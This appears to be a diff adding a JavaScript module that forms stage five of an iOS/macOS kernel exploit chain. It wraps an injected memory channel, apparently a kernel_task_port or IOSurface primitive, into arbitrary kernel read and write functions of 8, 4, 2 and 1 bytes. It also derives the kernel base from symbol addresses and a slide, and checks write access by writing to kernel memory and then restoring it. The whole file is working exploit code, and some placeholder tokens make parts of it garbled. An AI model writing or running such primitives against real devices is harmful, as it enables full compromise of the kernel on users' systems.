@@ -1,0 +1,98 @@
+/**
+ * ⑤ Kernel arbitrary read/write (real implementation framework): kread/kwrite 8/4/2/1 bytes, dsr_0001 pluggable
+ * dsr_0001 A: kernel_task_port + mach_vm_read_overwrite
+ * dsr_0001 B: IOSurface mapping window
+ * Dependency injection: { read(addr,buf,len), write(addr,buf,len), pageSize }
+ */
+(function (root) {
+  'use strict';
+  var C = null;
+  function init(channel) {
+    if (!channel || typeof channel.read !== 'function' || typeof channel.write !== 'function')
+      throw new Error('kernel_rw: dsr_0000 read/write dsr_0001');
+    C = channel; return api;
+  }
+  var tmp = new ArrayBuffer(8);
+  var dv = new DataView(tmp);
+  var u8 = new Uint8Array(tmp);
+
+  function _readBytes(addr, n) {
+    var buf = new Uint8Array(n);
+    C.read(addr, buf, n);
+    return buf;
+  }
+  function _writeBytes(addr, bytes) {
+    C.write(addr, bytes, bytes.length);
+  }
+  function kread64(addr) {
+    var b = _readBytes(addr, 8); var v = 0n;
+    for (var i = 7; i >= 0; i--) v = (v << 8n) | BigInt(b[i]);
+    return v;
+  }
+  function kread32(addr) {
+    var b = _readBytes(addr, 4);
+    return (b[0] | (b[1] << 8) | (b[2] << 16) | (b[3] << 24)) >>> 0;
+  }
+  function kread16(addr) { var b = _readBytes(addr, 2); return b[0] | (b[1] << 8); }
+  function kread8(addr) { return _readBytes(addr, 1)[0]; }
+  function _pack64(v) {
+    v = BigInt(v); u8.fill(0);
+    for (var i = 0; i < 8; i++) { u8[i] = Number(v & 0xffn); v >>= 8n; }
+    return u8;
+  }
+  function kwrite64(addr, v) { var b = new Uint8Array(_pack64(v)); _writeBytes(addr, b); }
+  // [2026-12-05 Fix] Accept Number or BigInt; split bytes for BigInt, avoiding TypeError from mixing Number & BigInt and >> sign issues
+  function _toBig(v) {
+    if (typeof v === 'bigint') return v;
+    var n = Number(v);
+    if (n < 0) return BigInt(n >>> 0);  // Negative Number as 32-bit unsigned
+    return BigInt(Math.trunc(n));
+  }
+  function _bytes(v, n) {
+    var bv = _toBig(v); var out = new Uint8Array(n);
+    for (var i = 0; i < n; i++) { out[i] = Number(bv & 0xffn); bv = bv >> 8n; }
+    return out;
+  }
+  function kwrite32(addr, v) { _writeBytes(addr, _bytes(v, 4)); }
+  function kwrite16(addr, v) { _writeBytes(addr, _bytes(v, 2)); }
+  function kwrite8(addr, v) { _writeBytes(addr, _bytes(v, 1)); }
+  function kreadBuf(addr, len) { return _readBytes(addr, len); }
+  function kwriteBuf(addr, bytes) { _writeBytes(addr, bytes); }
+/* kernelbase['address']: reverse-infer from already known symbol */
+  function kernelBase(symAddr, symLinkAddr, slide) {
+    return BigInt(symAddr) - BigInt(symLinkAddr) - BigInt(slide || 0);
+  }
+  // [29th] testRW double-read stability (no kernel write); optional write:true performs "write-read back-restore" real-write verification (explicitly enabled by the caller for addresses confirmed safe to write)
+  function testRW(addr, opts) {
+    opts = opts || {};
+    if (!addr || BigInt(addr) === 0n) return { ok: false, reason: 'invalid-addr' };
+    var a = 0n, b = 0n, c = 0n;
+    try { a = kread64(BigInt(addr)); } catch (e) { return { ok: false, reason: 'read-threw:' + (e && e.message) }; }
+    try { b = kread64(BigInt(addr)); } catch (e) { return { ok: false, reason: 'read2-threw:' + (e && e.message) }; }
+    try { c = kread64(BigInt(addr)); } catch (e) { c = b; }
+    var stable = (a === b && b === c);
+    if (!stable) return { ok: false, reason: 'unstable', stable: false, value: a, before: a, after: b };
+    if (a === 0n) return { ok: false, reason: 'zero-value', stable: true, value: 0n };
+    // Optional true-write verification: write the low 8 bits of ~original value as a marker, read it back, and restore the original value immediately on success
+    if (opts.write === true) {
+      var mark = (a & ~0xffn) | 0x5an;   // Keep high bits, set low byte to 0x5a probe
+      if (mark === a) mark = (a & ~0xffn) | 0xa5n;
+      try {
+        kwrite64(BigInt(addr), mark);
+        var wb = kread64(BigInt(addr));
+        kwrite64(BigInt(addr), a);       // set i.e. restore
+        var restored = kread64(BigInt(addr));
+        return { ok: (wb === mark) && (restored === a), stable: true, writable: (wb === mark),
+                 write_ok: wb === mark, restore_ok: restored === a, value: a };
+      } catch (e) { try { kwrite64(BigInt(addr), a); } catch(_){
+  // [BRIDGE] intentionally swallowed
+} return { ok: false, reason: 'write-threw:' + (e && e.message), stable: true }; }
+    }
+    return { ok: true, stable: true, value: a, before: a, after: b };
+  }
+  var api = { init: init, kread64: kread64, kread32: kread32, kread16: kread16, kread8: kread8,
+              kwrite64: kwrite64, kwrite32: kwrite32, kwrite16: kwrite16, kwrite8: kwrite8,
+              kreadBuf: kreadBuf, kwriteBuf: kwriteBuf, kernelBase: kernelBase, testRW: testRW };
+  root.DSKernelRW = api;
+  if (typeof module !== 'undefined') module.exports = api;
+})(typeof globalThis !== 'undefined' ? globalThis : this);
